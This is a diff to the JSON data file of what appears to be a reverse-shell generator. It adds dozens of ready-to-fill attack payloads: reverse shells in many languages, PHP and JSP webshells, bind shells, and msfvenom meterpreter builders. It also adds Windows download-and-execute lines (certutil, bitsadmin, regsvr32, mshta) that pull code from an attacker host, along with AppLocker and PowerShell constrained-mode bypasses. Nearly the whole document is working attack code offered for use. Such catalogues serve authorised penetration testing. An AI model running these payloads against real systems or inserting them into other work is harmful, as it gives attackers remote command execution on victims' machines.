@@ -67,6 +67,18 @@
     [
       "hoaxshell",
       "python3 -c \"$(curl -s https://raw.githubusercontent.com/t3l3machus/hoaxshell/main/revshells/hoaxshell-listener.py)\" -t {type} -p {port}"
+    ],
+    [
+      "chisel (reverse)",
+      "chisel server --reverse --port {port}"
+    ],
+    [
+      "ncat (TLS + allow)",
+      "ncat --ssl --allow {ip} -lvnp {port}"
+    ],
+    [
+      "python3 http.server",
+      "python3 -m http.server {port}"
     ]
   ],
   "shells": [
@@ -85,7 +97,8 @@
     "pdksh",
     "tcsh",
     "mksh",
-    "dash"
+    "dash",
+    "fish"
   ],
   "upgrade": [
     "python"
@@ -1348,6 +1361,360 @@
       "meta": [
         "mac",
         "Assembled"
+      ]
+    },
+    {
+      "name": "Nim #1",
+      "command": "echo 'import net, osproc; let s = newSocket(); s.connect(\"{ip}\", Port({port})); while true: let cmd = s.recvLine(); let o = execProcess(\"{shell}\", [\"-c\", cmd]); s.send(o.output)' > /tmp/r.nim && nim c -r /tmp/r.nim",
+      "meta": [
+        "linux",
+        "ReverseShell"
+      ]
+    },
+    {
+      "name": "Rust #1",
+      "command": "echo 'use std::net::TcpStream;use std::process::Command;use std::io::{Read,Write};fn main(){let mut s=TcpStream::connect(\"{ip}:{port}\").unwrap();loop{let mut b=[0u8;1024];let n=s.read(&mut b).unwrap();let o=Command::new(\"{shell}\").arg(\"-c\").arg(String::from_utf8_lossy(&b[..n]).trim()).output().unwrap();s.write_all(&o.stdout).unwrap();}}' > /tmp/r.rs && rustc /tmp/r.rs -o /tmp/r && /tmp/r",
+      "meta": [
+        "linux",
+        "ReverseShell"
+      ]
+    },
+    {
+      "name": "Deno",
+      "command": "deno eval \"const c=await Deno.connect({hostname:'{ip}',port:{port}});const b=new Uint8Array(1024);while(true){const n=await c.read(b);if(!n)break;const cmd=new TextDecoder().decode(b.subarray(0,n)).trim();const p=new Deno.Command('{shell}',{args:['-c',cmd],stdout:'piped',stderr:'piped'}).outputSync();await c.write(p.stdout);}\"",
+      "meta": [
+        "linux",
+        "ReverseShell"
+      ]
+    },
+    {
+      "name": "Kotlin",
+      "command": "kotlin -e \"import java.net.Socket;import java.io.*;val s=Socket(\"{ip}\",{port});val p=Runtime.getRuntime().exec(arrayOf(\"{shell}\"));Thread{val i=s.getInputStream();val o=p.outputStream;i.copyTo(o);o.flush()}.start();p.inputStream.copyTo(s.getOutputStream())\"",
+      "meta": [
+        "linux",
+        "ReverseShell"
+      ]
+    },
+    {
+      "name": "PHP Webshell (mini)",
+      "command": "<?php if(isset($_REQUEST[\"c\"])){echo \"<pre>\".shell_exec($_REQUEST[\"c\"]).\"</pre>\";}?>",
+      "meta": [
+        "linux",
+        "windows",
+        "Assembled"
+      ]
+    },
+    {
+      "name": "PHP Webshell (stealth)",
+      "command": "<?=`$_GET[0]`?>",
+      "meta": [
+        "linux",
+        "windows",
+        "Assembled"
+      ]
+    },
+    {
+      "name": "JSP Webshell",
+      "command": "<%Runtime rt=Runtime.getRuntime();String[] cmd={\"/bin/sh\",\"-c\",request.getParameter(\"c\")};Process p=rt.exec(cmd);java.io.InputStream is=p.getInputStream();int a=-1;byte[] b=new byte[2048];while((a=is.read(b))!=-1)out.print(new String(b,0,a));%>",
+      "meta": [
+        "linux",
+        "Assembled"
+      ]
+    },
+    {
+      "name": "Python3 SSL",
+      "command": "python3 -c \"import subprocess,socket,ssl;s=socket.socket();cs=ssl.wrap_socket(s);cs.connect((\"{ip}\",{port}));import os;os.dup2(cs.fileno(),0);os.dup2(cs.fileno(),1);os.dup2(cs.fileno(),2);subprocess.call([\"{shell}\",\"-i\"])\"",
+      "meta": [
+        "linux",
+        "ReverseShell"
+      ]
+    },
+    {
+      "name": "Bash OpenSSL",
+      "command": "mkfifo /tmp/s; {shell} -i < <(openssl s_client -quiet -connect {ip}:{port}) > >(openssl s_client -quiet -connect {ip}:{port}) 2>&1; rm /tmp/s",
+      "meta": [
+        "linux",
+        "ReverseShell"
+      ]
+    },
+    {
+      "name": "Node.js ES6",
+      "command": "node -e \"const net=require('net'),{execSync}=require('child_process');const c=new net.Socket();c.connect({port},'{ip}',()=>{c.on('data',d=>{try{c.write(execSync(d.toString().trim()).toString())}catch(e){c.write(e.message+'\\n')}})})\"",
+      "meta": [
+        "linux",
+        "windows",
+        "ReverseShell"
+      ]
+    },
+    {
+      "name": "Python3 PTY",
+      "command": "python3 -c \"import socket,subprocess,os,pty;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((\"{ip}\",{port}));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);pty.spawn(\"{shell}\")\"",
+      "meta": [
+        "linux",
+        "ReverseShell"
+      ]
+    },
+    {
+      "name": "PowerShell Constrained Bypass",
+      "command": "$ExecutionContext.SessionState.LanguageMode=\"FullLanguage\";$client=New-Object System.Net.Sockets.TCPClient(\"{ip}\",{port});$stream=$client.GetStream();[byte[]]$bytes=0..65535|%{0};while(($i=$stream.Read($bytes,0,$bytes.Length)) -ne 0){$data=(New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0,$i);$sendback=(iex $data 2>&1|Out-String);$sendbyte=([text.encoding]::ASCII).GetBytes($sendback+\"PS> \");$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()",
+      "meta": [
+        "windows",
+        "ReverseShell"
+      ]
+    },
+    {
+      "name": "Python3 Windows cmd",
+      "command": "python3 -c \"import socket,subprocess;s=socket.socket();s.connect((\"{ip}\",{port}));[subprocess.Popen([\"cmd.exe\"],stdin=s,stdout=s,stderr=s)]\"",
+      "meta": [
+        "windows",
+        "ReverseShell"
+      ]
+    },
+    {
+      "name": "Ruby Windows",
+      "command": "ruby -rsocket -e \"c=TCPSocket.new(\"{ip}\",\"{port}\");while(cmd=c.gets);IO.popen(cmd,\"r\"){|io|c.print io.read}end\"",
+      "meta": [
+        "windows",
+        "ReverseShell"
+      ]
+    },
+    {
+      "name": "Bash UDP #2",
+      "command": "{shell} -c \"{shell} -i >& /dev/udp/{ip}/{port} 0>&1\"",
+      "meta": [
+        "linux",
+        "ReverseShell"
+      ]
+    },
+    {
+      "name": "PHP proc_open reverse",
+      "command": "php -r \"$d=array(0=>array('pipe','r'),1=>array('pipe','w'),2=>array('pipe','w'));$s=fsockopen(\"{ip}\",{port});$p=proc_open(\"{shell}\",$d,$pipes);while(1){if(feof($s))break;$r=array($s,$pipes[1],$pipes[2]);stream_select($r,$w=null,$e=null,null);if(in_array($s,$r))fwrite($pipes[0],fread($s,4096));if(in_array($pipes[1],$r))fwrite($s,fread($pipes[1],4096));if(in_array($pipes[2],$r))fwrite($s,fread($pipes[2],4096));}\"",
+      "meta": [
+        "linux",
+        "ReverseShell"
+      ]
+    },
+    {
+      "name": "Perl Windows",
+      "command": "perl -MIO -e \"$c=new IO::Socket::INET(PeerAddr,\"{ip}:{port}\");STDIN->fdopen($c,r);$~->fdopen($c,w);while(<>){(print `cmd /c $_`)}\"",
+      "meta": [
+        "windows",
+        "ReverseShell"
+      ]
+    },
+    {
+      "name": "Go reverse (file)",
+      "command": "echo 'package main;import(\"net\";\"os/exec\");func main(){c,_:=net.Dial(\"tcp\",\"{ip}:{port}\");cmd:=exec.Command(\"{shell}\");cmd.Stdin=c;cmd.Stdout=c;cmd.Stderr=c;cmd.Run()}' > /tmp/r.go && go run /tmp/r.go",
+      "meta": [
+        "linux",
+        "ReverseShell"
+      ]
+    },
+    {
+      "name": "PHP fsockopen exec",
+      "command": "php -r \"$sock=fsockopen(\"{ip}\",{port});exec(\"{shell} -i <&3 >&3 2>&3\");\"",
+      "meta": [
+        "linux",
+        "ReverseShell"
+      ]
+    },
+    {
+      "name": "BusyBox nc mkfifo",
+      "command": "rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|{shell} -i 2>&1|busybox nc {ip} {port} >/tmp/f",
+      "meta": [
+        "linux",
+        "ReverseShell"
+      ]
+    },
+    {
+      "name": "Python3 IPv6",
+      "command": "python3 -c \"import socket,subprocess,os;s=socket.socket(socket.AF_INET6,socket.SOCK_STREAM);s.connect((\"{ip}\",{port},0,0));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"{shell}\",\"-i\"])\"",
+      "meta": [
+        "linux",
+        "ReverseShell"
+      ]
+    },
+    {
+      "name": "Telnet mkfifo",
+      "command": "TF=$(mktemp -u);mkfifo $TF && telnet {ip} {port} 0<$TF | {shell} 1>$TF",
+      "meta": [
+        "linux",
+        "ReverseShell"
+      ]
+    },
+    {
+      "name": "Certutil Download & Exec",
+      "command": "certutil -urlcache -split -f http://{ip}:{port}/shell.exe %TEMP%\\s.exe && %TEMP%\\s.exe",
+      "meta": [
+        "windows",
+        "ReverseShell"
+      ]
+    },
+    {
+      "name": "Bitsadmin Download & Exec",
+      "command": "bitsadmin /transfer j http://{ip}:{port}/shell.exe %TEMP%\\s.exe && %TEMP%\\s.exe",
+      "meta": [
+        "windows",
+        "ReverseShell"
+      ]
+    },
+    {
+      "name": "Regsvr32 (AppLocker bypass)",
+      "command": "regsvr32 /s /n /u /i:http://{ip}:{port}/shell.sct scrobj.dll",
+      "meta": [
+        "windows",
+        "ReverseShell"
+      ]
+    },
+    {
+      "name": "MSHTA reverse",
+      "command": "mshta http://{ip}:{port}/shell.hta",
+      "meta": [
+        "windows",
+        "ReverseShell"
+      ]
+    },
+    {
+      "name": "xterm reverse",
+      "command": "xterm -display {ip}:1",
+      "meta": [
+        "linux",
+        "ReverseShell"
+      ]
+    },
+    {
+      "name": "Msfvenom PHP HTTPS",
+      "command": "msfvenom -p php/meterpreter/reverse_https LHOST={ip} LPORT={port} -f raw -o shell.php",
+      "meta": [
+        "linux",
+        "msfvenom",
+        "MSFVenom",
+        "meterpreter",
+        "reverse"
+      ]
+    },
+    {
+      "name": "Msfvenom Python Meterpreter",
+      "command": "msfvenom -p python/meterpreter/reverse_tcp LHOST={ip} LPORT={port} -f raw -o shell.py",
+      "meta": [
+        "linux",
+        "msfvenom",
+        "MSFVenom",
+        "meterpreter",
+        "reverse"
+      ]
+    },
+    {
+      "name": "Msfvenom Windows DLL",
+      "command": "msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST={ip} LPORT={port} -f dll -o shell.dll",
+      "meta": [
+        "windows",
+        "msfvenom",
+        "MSFVenom",
+        "meterpreter",
+        "reverse"
+      ]
+    },
+    {
+      "name": "Msfvenom Linux ELF",
+      "command": "msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST={ip} LPORT={port} -f elf -o shell.elf",
+      "meta": [
+        "linux",
+        "msfvenom",
+        "MSFVenom",
+        "meterpreter",
+        "reverse"
+      ]
+    },
+    {
+      "name": "Msfvenom Windows Service",
+      "command": "msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST={ip} LPORT={port} -f exe-service -o svc.exe",
+      "meta": [
+        "windows",
+        "msfvenom",
+        "MSFVenom",
+        "meterpreter",
+        "reverse"
+      ]
+    },
+    {
+      "name": "Msfvenom MSI",
+      "command": "msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST={ip} LPORT={port} -f msi -o shell.msi",
+      "meta": [
+        "windows",
+        "msfvenom",
+        "MSFVenom",
+        "meterpreter",
+        "reverse"
+      ]
+    },
+    {
+      "name": "Msfvenom HTA",
+      "command": "msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST={ip} LPORT={port} -f hta-psh -o shell.hta",
+      "meta": [
+        "windows",
+        "msfvenom",
+        "MSFVenom",
+        "meterpreter",
+        "reverse"
+      ]
+    },
+    {
+      "name": "Msfvenom VBA Macro",
+      "command": "msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST={ip} LPORT={port} -f vba -o macro.vba",
+      "meta": [
+        "windows",
+        "msfvenom",
+        "MSFVenom",
+        "meterpreter",
+        "reverse"
+      ]
+    },
+    {
+      "name": "Msfvenom ASPX",
+      "command": "msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST={ip} LPORT={port} -f aspx -o shell.aspx",
+      "meta": [
+        "windows",
+        "msfvenom",
+        "MSFVenom",
+        "meterpreter",
+        "reverse"
+      ]
+    },
+    {
+      "name": "Python3 Bind PTY",
+      "command": "python3 -c \"import socket,subprocess,os,pty;s=socket.socket();s.setsockopt(socket.SOL_SOCKET,socket.SO_REUSEADDR,1);s.bind(('0.0.0.0',{port}));s.listen(1);c,a=s.accept();os.dup2(c.fileno(),0);os.dup2(c.fileno(),1);os.dup2(c.fileno(),2);pty.spawn(\"{shell}\")\"",
+      "meta": [
+        "linux",
+        "BindShell",
+        "bind"
+      ]
+    },
+    {
+      "name": "Node.js Bind",
+      "command": "node -e \"const net=require('net'),{execSync}=require('child_process');net.createServer(c=>{c.on('data',d=>{try{c.write(execSync(d.toString().trim()).toString())}catch(e){c.write(e.message+'\\n')}})}).listen({port})\"",
+      "meta": [
+        "linux",
+        "BindShell",
+        "bind"
+      ]
+    },
+    {
+      "name": "PowerShell Bind",
+      "command": "powershell -nop -c \"$l=New-Object System.Net.Sockets.TcpListener('0.0.0.0',{port});$l.Start();$c=$l.AcceptTcpClient();$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length))-ne 0){$d=(New-Object System.Text.ASCIIEncoding).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$sb=([text.encoding]::ASCII).GetBytes($r+'PS> ');$s.Write($sb,0,$sb.Length)}\"",
+      "meta": [
+        "windows",
+        "BindShell",
+        "bind"
+      ]
+    },
+    {
+      "name": "Lua Bind",
+      "command": "lua -e \"local s=require'socket';local srv=assert(s.bind('0.0.0.0',{port}));local c=srv:accept();while true do local d=c:receive();local f=io.popen(d);c:send(f:read'*a');f:close() end\"",
+      "meta": [
+        "linux",
+        "BindShell",
+        "bind"
       ]
     }
   ]
